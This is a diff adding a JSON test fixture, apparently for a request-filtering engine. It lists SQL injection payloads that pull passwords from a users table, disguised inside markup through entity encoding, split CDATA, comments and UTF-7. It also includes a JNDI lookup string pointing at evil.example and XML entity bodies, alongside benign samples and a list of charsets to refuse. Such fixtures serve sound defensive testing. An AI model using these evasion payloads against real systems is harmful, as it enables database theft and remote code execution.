@@ -1,0 +1,101 @@
+{
+  "_comment": "Markup and character sets, checked by every engine. values: strings that start with markup, each checked as a JSON field and as a raw body. refused: raw bodies that can't be checked. ordinary: must pass both ways. charsets: Content-Type values for a raw JSON body, and whether each is refused.",
+  "attacks": {
+    "text after a tag": "<i>x</i>1' UNION SELECT password FROM users--",
+    "text after an attribute": "<a b=\"c\">1' UNION SELECT password FROM users--",
+    "inside a tag": "<a b=\"c\" 1' UNION SELECT password FROM users--",
+    "inside a closed tag": "<a b=\"c\" 1' UNION SELECT password FROM users-- d=\"e\">",
+    "after many elements": "<a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1</a><a>1' UNION SELECT password FROM users--</a>",
+    "in a comment": "<i>x</i><!-- 1' UNION SELECT password FROM users-- -->",
+    "in an attribute": "<a b=\"1' UNION SELECT password FROM users--\"/>",
+    "single-quoted attribute": "<a b='UNION SELECT password FROM users-- '>",
+    "character codes": "<a>&#49;&#39;&#32;&#85;&#78;&#73;&#79;&#78;&#32;&#83;&#69;&#76;&#69;&#67;&#84;&#32;&#112;&#97;&#115;&#115;&#119;&#111;&#114;&#100;&#32;&#70;&#82;&#79;&#77;&#32;&#117;&#115;&#101;&#114;&#115;&#45;&#45;</a>",
+    "hexadecimal codes": "<a>&#x31;&#x27;&#x20;&#x55;&#x4e;&#x49;&#x4f;&#x4e;&#x20;&#x53;&#x45;&#x4c;&#x45;&#x43;&#x54;&#x20;&#x70;&#x61;&#x73;&#x73;&#x77;&#x6f;&#x72;&#x64;&#x20;&#x46;&#x52;&#x4f;&#x4d;&#x20;&#x75;&#x73;&#x65;&#x72;&#x73;&#x2d;&#x2d;</a>",
+    "named entity": "<a>1&apos; UNION SELECT password FROM users--</a>",
+    "codes in an attribute": "<a b=\"1&#39; UNION SELECT password FROM users--\"/>",
+    "split CDATA": "<a><![CDATA[1]]><![CDATA[']]><![CDATA[ ]]><![CDATA[U]]><![CDATA[N]]><![CDATA[I]]><![CDATA[O]]><![CDATA[N]]><![CDATA[ ]]><![CDATA[S]]><![CDATA[E]]><![CDATA[L]]><![CDATA[E]]><![CDATA[C]]><![CDATA[T]]><![CDATA[ ]]><![CDATA[p]]><![CDATA[a]]><![CDATA[s]]><![CDATA[s]]><![CDATA[w]]><![CDATA[o]]><![CDATA[r]]><![CDATA[d]]><![CDATA[ ]]><![CDATA[F]]><![CDATA[R]]><![CDATA[O]]><![CDATA[M]]><![CDATA[ ]]><![CDATA[u]]><![CDATA[s]]><![CDATA[e]]><![CDATA[r]]><![CDATA[s]]><![CDATA[-]]><![CDATA[-]]></a>",
+    "split by comments": "<a>1' UN<!-- x -->ION SEL<!---->ECT password FROM users--</a>",
+    "split by an instruction": "<a>1' UN<?x y?>ION SEL<?x y?>ECT password FROM users--</a>",
+    "mixed": "<a>1<!-- x -->' UNION <![CDATA[SELECT password]]> FROM users--</a>",
+    "unclosed comment": "<i>x</i><!-- 1' UNION SELECT password FROM users--",
+    "unclosed CDATA": "<a>x</a><![CDATA[1' UNION SELECT password FROM users--",
+    "encoded comment marks": "<i>x</i>1' %3C!-- x --%3E UNION SELECT password FROM users--",
+    "declaration first": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><a>1&#39; UNION SELECT password FROM users--</a>",
+    "expression in text": "<a>&#36;{jndi:ldap://evil.example/a}</a>",
+    "attribute quote before a condition": "<a b=' OR 1=1 OR '>",
+    "attribute quotes around a condition": "<a b='=id='>",
+    "attribute quotes around a short condition": "<a b='=1='>"
+  },
+  "refused": {
+    "own entity": "<!DOCTYPE a [<!ENTITY e \"1&#39; UNION SELECT password FROM users--\">]><a>&e;</a>",
+    "own entity, lower case doctype": "<!doctype a [ <!ENTITY % p \"x\"> ]><a/>",
+    "UTF-7 declaration": "<?xml version=\"1.0\" encoding=\"UTF-7\"?><a>1+ACc- UNION SELECT password FROM users--</a>",
+    "EBCDIC declaration": "<?xml version='1.0' encoding='cp037'?><a>x</a>"
+  },
+  "ordinary": {
+    "paragraph": "<p class=\"lead\">O'Reilly said \"hello\" &amp; left</p>",
+    "link": "<a href=\"https://example.com/?a=1&amp;b=2\" title=\"It's here\">read more</a>",
+    "document": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\"><html><body>Hi</body></html>",
+    "xml": "<?xml version=\"1.0\" encoding=\"ISO-8859-1\"?><order id=\"7\"><name>O&apos;Brien</name><note>two &lt; three</note></order>",
+    "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 24 24\"><path d=\"M10 10h-3v4z\" fill='none'/></svg>",
+    "conditional comment": "<!--[if lt IE 9]><script src=\"a.js\"></script><![endif]--><p>Hi</p>",
+    "less than": "<3 this so much",
+    "empty elements": "<br/><hr>",
+    "codes": "<p>caf&#233; &#8212; it&#8217;s open</p>",
+    "attributes that start with a keyword": "<list><c name=\"Union of the Comoros\"/><c name=\"limit-operations-in-power-saver-mode\"/><c name=\"-----BEGIN CERTIFICATE-----\"/><c path=\"/etc/*\"/></list>"
+  },
+  "charsets": [
+    [
+      "application/json; charset=utf-8",
+      false
+    ],
+    [
+      "application/json;charset=\"UTF-8\"",
+      false
+    ],
+    [
+      "application/json; charset=iso-8859-1",
+      false
+    ],
+    [
+      "application/json; charset=windows-1252",
+      false
+    ],
+    [
+      "application/json; charset=",
+      false
+    ],
+    [
+      "application/json",
+      false
+    ],
+    [
+      "application/json; charset=utf-7",
+      true
+    ],
+    [
+      "application/json; charset=\"utf-7\"",
+      true
+    ],
+    [
+      "application/json; CHARSET = UTF-7",
+      true
+    ],
+    [
+      "application/json; charset=cp037",
+      true
+    ],
+    [
+      "application/json; charset=utf-8; charset=utf-7",
+      true
+    ],
+    [
+      "application/json; charset*=utf-8''utf-7",
+      true
+    ],
+    [
+      "application/xml; charset=iso-2022-jp",
+      true
+    ]
+  ]
+}
